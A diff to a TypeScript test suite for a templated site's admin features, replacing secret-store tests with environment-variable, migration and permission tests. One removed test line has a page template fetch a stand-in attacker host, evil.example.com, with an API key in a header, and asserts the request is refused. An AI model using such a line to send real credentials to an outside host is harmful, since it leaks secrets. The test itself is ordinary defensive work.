@@ -1,9 +1,10 @@
 import type { Tests } from "../../deps/testing.ts";
+import { CONFIG_MIGRATIONS } from "./db.ts";
+import { EnvStore } from "./env.ts";
 import en from "./i18n/en.json" with { type: "json" };
 import es from "./i18n/es.json" with { type: "json" };
 import ptBR from "./i18n/pt-BR.json" with { type: "json" };
 import { matchRoute, routeOf, siteRoutes } from "./site.ts";
-import { createSecret, replaceSecret, resolveSecrets } from "./template-secrets.ts";
 import { CHANCELA_SECRETS, type People, chancelaAnswer, kit, session } from "./testing/kit.ts";
 
 const files = (map: Record<string, string>) => Object.fromEntries(Object.entries(map).map(([path, text]) => [`site/${path}`, text]));
@@ -52,77 +53,73 @@ export default function ({ test, assert }: Tests) {
     assert.equal((await app.fetch("/admin/nothing")).status, 404, "reserved paths never reach the site");
   });
 
-  test("secrets: printing fails, other hosts are refused, values never leak, a new value drops the cache", async () => {
-    let calls = 0;
-    const logged: string[] = [];
+  test("environment variables: in pages, macros and fetch; escaped, empty when missing, and a new value is seen at once", async () => {
     const app = await kit({
-      http: async (request) => {
-        calls++;
-        return Response.json({ key: request.headers.get("Authorization"), n: calls });
-      },
+      http: async (request) => Response.json({ url: request.url, key: request.headers.get("Authorization"), n: app.calls.length }),
       manifest: {
+        env: ["PHONE", "NOT_SET"],
         files: files({
-          "print.html": '{{ secret("API_KEY") }}',
-          "concat.html": '{{ "x" ~ secret("API_KEY") }}',
-          "url.html": '{{ fetch("https://api.example.com/?k=" ~ secret("API_KEY")).status }}',
-          "ok.html": '{% set r = fetch("https://api.example.com/data", headers={"Authorization": "Bearer " ~ secret("API_KEY")}) %}{{ r.json.n }}|{{ r.json.key }}',
-          "other.html": '{% set r = fetch("https://evil.example.com/", headers={"X": secret("API_KEY")}) %}{{ r.error }}',
-          "missing.html": '{% set r = fetch("https://api.example.com/", headers={"X": secret("NOT_SET")}) %}{{ r.error }}',
+          "_macros.html": "{% macro phone() %}<b>{{ env.PHONE }}</b>{% endmacro %}",
+          "_partials/foot.html": "<i>{{ env.PHONE }}</i>",
+          "index.html": '{% import "_macros.html" as m %}{{ env.PHONE }}{{ m.phone() }}{% include "_partials/foot.html" %}[{{ env.NOT_SET }}]{% if env.NOT_SET %}never{% endif %}',
+          "main.css": "body{color:{{ env.COLOR }}}",
+          "posts.html": '{% set r = fetch(env.API_URL ~ "/posts", headers={"Authorization": "Bearer " ~ env.API_KEY}) %}{{ r.json.n if r.ok else r.error }}|{{ r.json.key }}|{{ r.json.url }}',
         }),
       },
     });
-    await createSecret(app.ctx, { name: "API_KEY", value: "sk-live-abcdef-1234", description: "", hosts: "api.example.com" }, "test");
-    const original = console.error;
-    console.error = (...args: unknown[]) => void logged.push(args.join(" "));
-    try {
-      for (const page of ["/print", "/concat", "/url"]) {
-        const response = await app.fetch(page);
-        const text = await response.text();
-        assert.equal(response.status, 500, page);
-        assert(!text.includes("sk-live"), `${page}: ${text}`);
-      }
-      assert.equal(await (await app.fetch("/ok")).text(), "1|Bearer [secret]", "the echoed key is redacted");
-      assert.equal(await (await app.fetch("/ok")).text(), "1|Bearer [secret]", "the second render comes from the cache");
-      assert.equal(await (await app.fetch("/other")).text(), "SECRET_HOST_NOT_ALLOWED");
-      assert.equal(await (await app.fetch("/missing")).text(), "SECRET_NOT_CONFIGURED");
-      assert.equal(calls, 1, "neither refused call left");
-      await app.ctx.settings.set("cache", { defaultTtl: 300 }, "test");
-      await replaceSecret(app.ctx, "API_KEY", { value: "sk-live-new-5678", description: "", hosts: "api.example.com" }, "test");
-      assert.equal(await (await app.fetch("/ok")).text(), "2|Bearer [secret]", "a new value is a new version: the cache no longer matches");
-    } finally {
-      console.error = original;
-    }
-    assert(!logged.join("\n").includes("sk-live"), "no value in the logs");
-    const html = await (await app.fetch("/admin/secrets")).text();
-    assert(!html.includes("sk-live"));
+    const text = async (path: string) => (await app.fetch(path)).text();
+    const warn = console.warn;
+    console.warn = () => {};
+    assert.equal(await text("/posts"), "FETCH_BAD_URL||", "a page whose variables are not configured yet still answers");
+    console.warn = warn;
+
+    const values = { PHONE: "<11> 4000", COLOR: "#fff", API_URL: "https://api.example.com", API_KEY: "key-1" };
+    for (const [name, value] of Object.entries(values)) assert.equal(await app.ctx.env.create({ name, value, description: "" }, "test"), null);
+    assert.equal(await text("/"), "&#60;11&#62; 4000<b>&#60;11&#62; 4000</b><i>&#60;11&#62; 4000</i>[]");
+    assert.equal(await text("/main.css"), "body{color:#fff}");
+    assert.equal(await text("/posts"), "1|Bearer key-1|https://api.example.com/posts");
+    assert.equal(await text("/posts"), "1|Bearer key-1|https://api.example.com/posts", "from the cache");
+    await app.ctx.env.update("API_KEY", { value: "key-2", description: "" }, "test");
+    assert.equal(await text("/posts"), "2|Bearer key-2|https://api.example.com/posts", "another key never gets the answer kept for the old one");
+
+    assert.equal(await app.ctx.env.create({ name: "PHONE", value: "x", description: "" }, "test"), "ENV_EXISTS");
+    assert.equal(await app.ctx.env.create({ name: "phone", value: "x", description: "" }, "test"), "ENV_NAME_INVALID");
+    assert.equal(await app.ctx.env.create({ name: "EMPTY", value: "", description: "" }, "test"), "ENV_VALUE_REQUIRED");
+    assert.equal(await app.ctx.env.update("NOPE", { value: "x", description: "" }, "test"), "ENV_NOT_FOUND");
+    assert.equal(await app.ctx.env.remove("PHONE", "test"), null);
+    assert.equal(await text("/"), "<b></b><i></i>[]");
   });
 
-  test("secrets are saved as typed; one encrypted by an older version opens only with its MASTER_KEY", async () => {
+  test("the update turns the template's secrets into variables, also inside the agent's APIs", async () => {
     const raw = Uint8Array.from({ length: 32 }, (_, i) => i);
     const iv = new Uint8Array(12);
     const b64 = (bytes: Uint8Array) => btoa(String.fromCharCode(...bytes));
     const url = (bytes: Uint8Array) => b64(bytes).replaceAll("+", "-").replaceAll("/", "_").replaceAll("=", "");
     const aes = await crypto.subtle.importKey("raw", raw, "AES-GCM", false, ["encrypt"]);
     const sealed = new Uint8Array(await crypto.subtle.encrypt({ name: "AES-GCM", iv }, aes, new TextEncoder().encode("old-value")));
-    const original = console.error;
-    console.error = () => {};
-    try {
-      for (const secrets of [{ MASTER_KEY: b64(raw) }, {}] as Record<string, string>[]) {
-        const { ctx } = await kit({ secrets });
-        for (const name of ["OLD", "NEW"]) await createSecret(ctx, { name, value: "v1.typed.value", description: "", hosts: "a.example" }, "test");
-        const [row] = await ctx.stores.config.query<{ value: string }>("SELECT value FROM template_secrets WHERE name = 'NEW'");
-        assert.equal(row!.value, "v1.typed.value");
-        await ctx.stores.config.query("UPDATE template_secrets SET value = ? WHERE name = 'OLD'", `v1.${url(iv)}.${url(sealed)}`);
-        const found = await resolveSecrets(ctx, ["OLD", "NEW"]);
-        assert.equal(found.get("NEW")?.value, "v1.typed.value");
-        assert.equal(found.get("OLD")?.value ?? null, secrets.MASTER_KEY ? "old-value" : null);
-      }
-    } finally {
-      console.error = original;
+
+    const { databases } = await kit();
+    const update = CONFIG_MIGRATIONS.findIndex((sql) => sql.startsWith("CREATE TABLE env_vars"));
+    const db = databases.open("config-before", CONFIG_MIGRATIONS.slice(0, update));
+    for (const [name, value] of [["OLD", `v1.${url(iv)}.${url(sealed)}`], ["NEW", "v1.typed.value"]] as const) {
+      await db.query("INSERT INTO template_secrets (name, value, last4, description, hosts, version, updated_by, updated_at) VALUES (?, ?, '', 'about', '[]', 3, 'ana@example.com', 7)", name, value);
     }
+    await db.query("INSERT INTO secret_audit (ts, name, action, actor) VALUES (7, 'NEW', 'replaced', 'ana@example.com')");
+    await db.query("UPDATE agent_apis SET headers = ?, fixed = ?", '{"A":"Bearer {secret:NEW}","B":"{secret:OLD}{secret:NOT_THERE}"}', '{"k":"plain {id}"}');
+
+    for (const sql of CONFIG_MIGRATIONS.slice(update)) await db.query(sql);
+    const [api] = await db.query<{ headers: string; fixed: string }>("SELECT headers, fixed FROM agent_apis");
+    assert.equal(api, { headers: '{"A":"Bearer {{ env.NEW }}","B":"{{ env.OLD }}{{ env.NOT_THERE }}"}', fixed: '{"k":"plain {id}"}' });
+    const store = (secrets: Record<string, string>) => new EnvStore(db, { get: (name) => secrets[name] ?? (() => { throw new Error("not set"); })() });
+    assert.equal(await store({ MASTER_KEY: b64(raw) }).values(), { NEW: "v1.typed.value", OLD: "old-value" });
+    assert.equal((await store({}).history(10)).map((row) => `${row.name} ${row.action}`), ["NEW replaced"]);
+    const error = console.error;
+    console.error = () => {};
+    assert.equal(await store({}).values(), { NEW: "v1.typed.value" }, "one encrypted by an older version opens only with its MASTER_KEY");
+    console.error = error;
   });
 
-  test("permissions by prop: readAll reads, writeAll changes, only admins delete secrets and change settings", async () => {
+  test("permissions by prop: readAll reads, writeAll changes, only admins delete variables and change settings", async () => {
     const people: People = {
       "reader-session-token-000001": { email: "rita@example.com", props: { readAll: true } },
       "writer-session-token-000001": { email: "wil@example.com", props: { writeAll: true } },
@@ -141,22 +138,28 @@ export default function ({ test, assert }: Tests) {
     });
     assert.equal((await app.fetch("/admin")).status, 302, "signed out goes to the sign-in");
     assert.equal((await as("nobody-session-token-000001", "/admin")).status, 403);
-    for (const path of ["/admin", "/admin/analytics", "/admin/agent", "/admin/cache", "/admin/secrets", "/admin/about", "/admin/analytics.csv"]) {
+    for (const path of ["/admin", "/admin/analytics", "/admin/agent", "/admin/cache", "/admin/env", "/admin/about", "/admin/analytics.csv"]) {
       assert.equal((await as("reader-session-token-000001", path)).status, 200, `reader ${path}`);
     }
     assert.equal((await as("reader-session-token-000001", "/admin/settings")).status, 403);
     assert.equal((await as("reader-session-token-000001", "/admin/cache/clear", { pattern: "" })).status, 403);
     assert.equal((await as("writer-session-token-000001", "/admin/cache/clear", { pattern: "" })).status, 303);
-    assert.equal((await as("reader-session-token-000001", "/admin/secrets", { name: "K", value: "v-1234", hosts: "a.example", description: "" })).status, 403);
-    assert.equal((await as("writer-session-token-000001", "/admin/secrets", { name: "K", value: "v-1234", hosts: "a.example", description: "" })).headers.get("Location"), "/admin/secrets?ok=saved");
-    assert.equal((await as("writer-session-token-000001", "/admin/secrets/K/delete", {})).status, 403);
+    assert.equal((await as("reader-session-token-000001", "/admin/env", { name: "K", value: "v-1234", description: "" })).status, 403);
+    assert.equal((await as("writer-session-token-000001", "/admin/env", { name: "K", value: "v-1234", description: "" })).headers.get("Location"), "/admin/env?ok=saved");
+    assert((await (await as("writer-session-token-000001", "/admin/env")).text()).includes("v-1234"), "who may change a value sees it");
+    assert(!(await (await as("reader-session-token-000001", "/admin/env")).text()).includes("v-1234"), "a reader does not");
+    assert.equal((await as("reader-session-token-000001", "/admin/env/K")).status, 403);
+    assert((await (await as("writer-session-token-000001", "/admin/env/K")).text()).includes('value="v-1234"'));
+    assert.equal((await as("writer-session-token-000001", "/admin/env/K", { value: "v-5678", description: "" })).headers.get("Location"), "/admin/env?ok=saved");
+    assert.equal(await app.ctx.env.values(), { K: "v-5678" });
+    assert.equal((await as("writer-session-token-000001", "/admin/env/K/delete", {})).status, 403);
     assert.equal((await as("writer-session-token-000001", "/admin/settings")).status, 403);
-    assert.equal((await as("boss-session-token-000001", "/admin/secrets/K/delete", {})).headers.get("Location"), "/admin/secrets?ok=deleted");
+    assert.equal((await as("boss-session-token-000001", "/admin/env/K/delete", {})).headers.get("Location"), "/admin/env?ok=deleted");
     assert.equal((await as("boss-session-token-000001", "/admin/settings", { timeZone: "Europe/Lisbon", retentionDays: "30" })).status, 303);
     assert.equal((await app.ctx.settings.get("general")).retentionDays, 30);
-    const audit = await (await as("writer-session-token-000001", "/admin/secrets")).text();
+    const audit = await (await as("writer-session-token-000001", "/admin/env")).text();
     assert(!audit.includes("Histórico"), "the audit log is for administrators");
-    assert((await (await as("boss-session-token-000001", "/admin/secrets")).text()).includes("Histórico"));
+    assert((await (await as("boss-session-token-000001", "/admin/env")).text()).includes("Histórico"));
     const api = await app.fetch("/admin/api/dashboard", { headers: { Authorization: "Bearer cht_reader-api-token-0000000001" } });
     assert.equal(api.status, 200);
     assert("today" in ((await api.json()) as object));
